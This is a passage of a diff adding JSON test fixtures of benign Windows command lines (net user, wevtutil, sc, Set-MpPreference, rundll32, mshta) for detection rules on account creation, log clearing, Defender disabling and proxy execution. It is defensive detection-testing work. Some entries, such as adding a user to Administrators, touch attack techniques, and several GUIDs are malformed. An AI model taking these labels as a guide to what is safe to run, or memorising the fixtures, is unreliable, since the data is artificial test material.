+        "parent_process_guid": "{66666666-6666-6666-6666-666666666672}"
+      },
+      "expected_alert": false,
+      "reason": "net user /delete removes account, not creation",
+      "mitre_technique": "T1136.001",
+      "mitre_tactic": "TA0003"
+    },
+    {
+      "scenario_id": "benign-st-021-003",
+      "rule_id": "sentinelforge.detection.local_account_creation",
+      "description": "net user /domain domain query",
+      "child": {
+        "name": "net.exe",
+        "pid": 6013,
+        "ppid": 1003,
+        "host": "host-c",
+        "command_line": "net user /domain",
+        "event_id": "evt-benign-st-021-003",
+        "process_guid": "{55555555-5555-5555-5555-555555555563}",
+        "parent_process_guid": "{66666666-6666-6666-6666-666666666673}"
+      },
+      "expected_alert": false,
+      "reason": "net user /domain lists domain accounts, not creation",
+      "mitre_technique": "T1136.001",
+      "mitre_tactic": "TA0003"
+    },
+    {
+      "scenario_id": "benign-st-021-004",
+      "rule_id": "sentinelforge.detection.local_account_creation",
+      "description": "net localgroup group management",
+      "child": {
+        "name": "net.exe",
+        "pid": 6014,
+        "ppid": 1004,
+        "host": "host-d",
+        "command_line": "net localgroup Administrators jdoe /add",
+        "event_id": "evt-benign-st-021-004",
+        "process_guid": "{55555555-5555-5555-5555-555555555564}",
+        "parent_process_guid": "{66666666-6666-6666-6666-666666666674}"
+      },
+      "expected_alert": false,
+      "reason": "net localgroup /add adds to group, not user creation",
+      "mitre_technique": "T1136.001",
+      "mitre_tactic": "TA0003"
+    },
+    {
+      "scenario_id": "benign-st-021-005",
+      "rule_id": "sentinelforge.detection.local_account_creation",
+      "description": "net user legitimate admin account check",
+      "child": {
+        "name": "net1.exe",
+        "pid": 6015,
+        "ppid": 1005,
+        "host": "host-e",
+        "command_line": "net1 user administrator",
+        "event_id": "evt-benign-st-021-005",
+        "process_guid": "{55555555-5555-5555-5555-555555555565}",
+        "parent_process_guid": "{66666666-6666-6666-6666-666666666675}"
+      },
+      "expected_alert": false,
+      "reason": "net1 user without /add is account info query",
+      "mitre_technique": "T1136.001",
+      "mitre_tactic": "TA0003"
+    },
+    {
+      "scenario_id": "benign-st-022-001",
+      "rule_id": "sentinelforge.detection.event_log_clearing",
+      "description": "wevtutil el event log listing",
+      "child": {
+        "name": "wevtutil.exe",
+        "pid": 7011,
+        "ppid": 1001,
+        "host": "host-a",
+        "command_line": "wevtutil el",
+        "event_id": "evt-benign-st-022-001",
+        "process_guid": "{77777777-7777-7777-7777-777777777781}",
+        "parent_process_guid": "{88888888-8888-8888-8888-888888888891}"
+      },
+      "expected_alert": false,
+      "reason": "wevtutil el lists event logs, does not clear them",
+      "mitre_technique": "T1070.001",
+      "mitre_tactic": "TA0005"
+    },
+    {
+      "scenario_id": "benign-st-022-002",
+      "rule_id": "sentinelforge.detection.event_log_clearing",
+      "description": "wevtutil qe Security query events",
+      "child": {
+        "name": "wevtutil.exe",
+        "pid": 7012,
+        "ppid": 1002,
+        "host": "host-b",
+        "command_line": "wevtutil qe Security /c:10 /f:text",
+        "event_id": "evt-benign-st-022-002",
+        "process_guid": "{77777777-7777-7777-7777-777777777782}",
+        "parent_process_guid": "{88888888-8888-8888-8888-888888888892}"
+      },
+      "expected_alert": false,
+      "reason": "wevtutil qe queries events, does not clear logs",
+      "mitre_technique": "T1070.001",
+      "mitre_tactic": "TA0005"
+    },
+    {
+      "scenario_id": "benign-st-022-003",
+      "rule_id": "sentinelforge.detection.event_log_clearing",
+      "description": "wevtutil gl Security get log info",
+      "child": {
+        "name": "wevtutil.exe",
+        "pid": 7013,
+        "ppid": 1003,
+        "host": "host-c",
+        "command_line": "wevtutil gl Security",
+        "event_id": "evt-benign-st-022-003",
+        "process_guid": "{77777777-7777-7777-7777-777777777783}",
+        "parent_process_guid": "{88888888-8888-8888-8888-888888888893}"
+      },
+      "expected_alert": false,
+      "reason": "wevtutil gl gets log information, does not clear logs",
+      "mitre_technique": "T1070.001",
+      "mitre_tactic": "TA0005"
+    },
+    {
+      "scenario_id": "benign-st-022-004",
+      "rule_id": "sentinelforge.detection.event_log_clearing",
+      "description": "wevtutil epl Security export log",
+      "child": {
+        "name": "wevtutil.exe",
+        "pid": 7014,
+        "ppid": 1004,
+        "host": "host-d",
+        "command_line": "wevtutil epl Security C:\\\\temp\\\\security.evtx",
+        "event_id": "evt-benign-st-022-004",
+        "process_guid": "{77777777-7777-7777-7777-777777777784}",
+        "parent_process_guid": "{88888888-8888-8888-8888-888888888894}"
+      },
+      "expected_alert": false,
+      "reason": "wevtutil epl exports log, does not clear it",
+      "mitre_technique": "T1070.001",
+      "mitre_tactic": "TA0005"
+    },
+    {
+      "scenario_id": "benign-st-022-005",
+      "rule_id": "sentinelforge.detection.event_log_clearing",
+      "description": "wevtutil cl with missing log name argument",
+      "child": {
+        "name": "wevtutil.exe",
+        "pid": 7015,
+        "ppid": 1005,
+        "host": "host-e",
+        "command_line": "wevtutil cl",
+        "event_id": "evt-benign-st-022-005",
+        "process_guid": "{77777777-7777-7777-7777-777777777785}",
+        "parent_process_guid": "{88888888-8888-8888-8888-888888888895}"
+      },
+      "expected_alert": false,
+      "reason": "wevtutil cl without log name argument is malformed, not log clearing",
+      "mitre_technique": "T1070.001",
+      "mitre_tactic": "TA0005"
+    },
+    {
+      "scenario_id": "benign-st-023-001",
+      "rule_id": "sentinelforge.detection.disable_defender",
+      "description": "Get-MpPreference legitimate Defender query",
+      "child": {
+        "name": "powershell.exe",
+        "pid": 8011,
+        "ppid": 1001,
+        "host": "host-a",
+        "command_line": "powershell.exe -Command Get-MpPreference",
+        "event_id": "evt-benign-st-023-001",
+        "process_guid": "{99999999-9999-9999-9999-9999999999a1}",
+        "parent_process_guid": "{aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaab1}"
+      },
+      "expected_alert": false,
+      "reason": "Get-MpPreference queries Defender settings, does not disable",
+      "mitre_technique": "T1562.001",
+      "mitre_tactic": "TA0005"
+    },
+    {
+      "scenario_id": "benign-st-023-002",
+      "rule_id": "sentinelforge.detection.disable_defender",
+      "description": "sc query WinDefend service status",
+      "child": {
+        "name": "sc.exe",
+        "pid": 8012,
+        "ppid": 1002,
+        "host": "host-b",
+        "command_line": "sc query WinDefend",
+        "event_id": "evt-benign-st-023-002",
+        "process_guid": "{99999999-9999-9999-9999-9999999999a2}",
+        "parent_process_guid": "{aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaab2}"
+      },
+      "expected_alert": false,
+      "reason": "sc query checks service status, does not stop",
+      "mitre_technique": "T1562.001",
+      "mitre_tactic": "TA0005"
+    },
+    {
+      "scenario_id": "benign-st-023-003",
+      "rule_id": "sentinelforge.detection.disable_defender",
+      "description": "net start WinDefend service start",
+      "child": {
+        "name": "net.exe",
+        "pid": 8013,
+        "ppid": 1003,
+        "host": "host-c",
+        "command_line": "net start WinDefend",
+        "event_id": "evt-benign-st-023-003",
+        "process_guid": "{99999999-9999-9999-9999-9999999999a3}",
+        "parent_process_guid": "{aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaab3}"
+      },
+      "expected_alert": false,
+      "reason": "net start starts service, does not stop/disable",
+      "mitre_technique": "T1562.001",
+      "mitre_tactic": "TA0005"
+    },
+    {
+      "scenario_id": "benign-st-023-004",
+      "rule_id": "sentinelforge.detection.disable_defender",
+      "description": "Set-MpPreference -MAPSReporting legitimate telemetry config",
+      "child": {
+        "name": "powershell.exe",
+        "pid": 8014,
+        "ppid": 1004,
+        "host": "host-d",
+        "command_line": "powershell -Command Set-MpPreference -MAPSReporting Advanced",
+        "event_id": "evt-benign-st-023-004",
+        "process_guid": "{99999999-9999-9999-9999-9999999999a4}",
+        "parent_process_guid": "{aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaab4}"
+      },
+      "expected_alert": false,
+      "reason": "Set-MpPreference -MAPSReporting configures telemetry, not disablement",
+      "mitre_technique": "T1562.001",
+      "mitre_tactic": "TA0005"
+    },
+    {
+      "scenario_id": "benign-st-023-005",
+      "rule_id": "sentinelforge.detection.disable_defender",
+      "description": "sc start WinDefend service start",
+      "child": {
+        "name": "sc.exe",
+        "pid": 8015,
+        "ppid": 1005,
+        "host": "host-e",
+        "command_line": "sc start WinDefend",
+        "event_id": "evt-benign-st-023-005",
+        "process_guid": "{99999999-9999-9999-9999-9999999999a5}",
+        "parent_process_guid": "{aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaab5}"
+      },
+      "expected_alert": false,
+      "reason": "sc start starts service, does not stop/disable",
+      "mitre_technique": "T1562.001",
+      "mitre_tactic": "TA0005"
+    },
+    {
+      "scenario_id": "benign-st-024-001",
+      "rule_id": "sentinelforge.detection.lolbin_proxy_execution",
+      "description": "mshta.exe local HTA file (no remote)",
+      "child": {
+        "name": "mshta.exe",
+        "pid": 9011,
+        "ppid": 1001,
+        "host": "host-a",
+        "command_line": "mshta.exe C:\\\\Windows\\\\System32\\\\mshta.exe",
+        "event_id": "evt-benign-st-024-001",
+        "process_guid": "{bbbbbbbb-bbbb-bbbb-bbbb-bbbbbbbbbbbc1}",
+        "parent_process_guid": "{cccccccc-cccc-cccc-cccc-cccccccccccd1}"
+      },
+      "expected_alert": false,
+      "reason": "mshta.exe with local path, not remote execution",
+      "mitre_technique": "T1218",
+      "mitre_tactic": "TA0005"
+    },
+    {
+      "scenario_id": "benign-st-024-002",
+      "rule_id": "sentinelforge.detection.lolbin_proxy_execution",
+      "description": "rundll32.exe legitimate system DLL",
+      "child": {
+        "name": "rundll32.exe",
+        "pid": 9012,
+        "ppid": 1002,
+        "host": "host-b",
+        "command_line": "rundll32.exe shell32.dll,Control_RunDLL",
+        "event_id": "evt-benign-st-024-002",
+        "process_guid": "{bbbbbbbb-bbbb-bbbb-bbbb-bbbbbbbbbbbc2}",
+        "parent_process_guid": "{cccccccc-cccc-cccc-cccc-cccccccccccd2}"
+      },
+      "expected_alert": false,
+      "reason": "rundll32.exe with legitimate system DLL (shell32.dll)",
+      "mitre_technique": "T1218",
+      "mitre_tactic": "TA0005"
+    },
+    {
+      "scenario_id": "benign-st-024-003",
+      "rule_id": "sentinelforge.detection.lolbin_proxy_execution",
+      "description": "regsvr32.exe legitimate system component",
+      "child": {
+        "name": "regsvr32.exe",
+        "pid": 9013,
+        "ppid": 1003,
+        "host": "host-c",
+        "command_line": "regsvr32.exe /s oleaut32.dll",
+        "event_id": "evt-benign-st-024-003",
+        "process_guid": "{bbbbbbbb-bbbb-bbbb-bbbb-bbbbbbbbbbbc3}",
+        "parent_process_guid": "{cccccccc-cccc-cccc-cccc-cccccccccccd3}"
+      },
+      "expected_alert": false,
+      "reason": "regsvr32.exe with legitimate system component",
+      "mitre_technique": "T1218",
+      "mitre_tactic": "TA0005"
+    },
+    {
+      "scenario_id": "benign-st-024-004",
+      "rule_id": "sentinelforge.detection.lolbin_proxy_execution",
+      "description": "mshta.exe without remote URL",
+      "child": {
+        "name": "mshta.exe",
+        "pid": 9014,
+        "ppid": 1004,
+        "host": "host-d",
+        "command_line": "mshta.exe",
+        "event_id": "evt-benign-st-024-004",
+        "process_guid": "{bbbbbbbb-bbbb-bbbb-bbbb-bbbbbbbbbbbc4}",
+        "parent_process_guid": "{cccccccc-cccc-cccc-cccc-cccccccccccd4}"
+      },
+      "expected_alert": false,
+      "reason": "mshta.exe with no arguments",
+      "mitre_technique": "T1218",
+      "mitre_tactic": "TA0005"
+    },
+    {
+      "scenario_id": "benign-st-024-005",
+      "rule_id": "sentinelforge.detection.lolbin_proxy_execution",
+      "description": "rundll32.exe from System32 (legitimate)",
+      "child": {
+        "name": "rundll32.exe",
+        "pid": 9015,
+        "ppid": 1005,
+        "host": "host-e",
+        "command_line": "C:\\\\Windows\\\\System32\\\\rundll32.exe printui.dll,PrintUIEntry /il",
+        "event_id": "evt-benign-st-024-005",
+        "process_guid": "{bbbbbbbb-bbbb-bbbb-bbbb-bbbbbbbbbbbc5}",
+        "parent_process_guid": "{cccccccc-cccc-cccc-cccc-cccccccccccd5}"
+      },
+      "expected_alert": false,
+      "reason": "rundll32.exe from System32 with legitimate printui.dll",
+      "mitre_technique": "T1218",
+      "mitre_tactic": "TA0005"
     }
   ]
 }
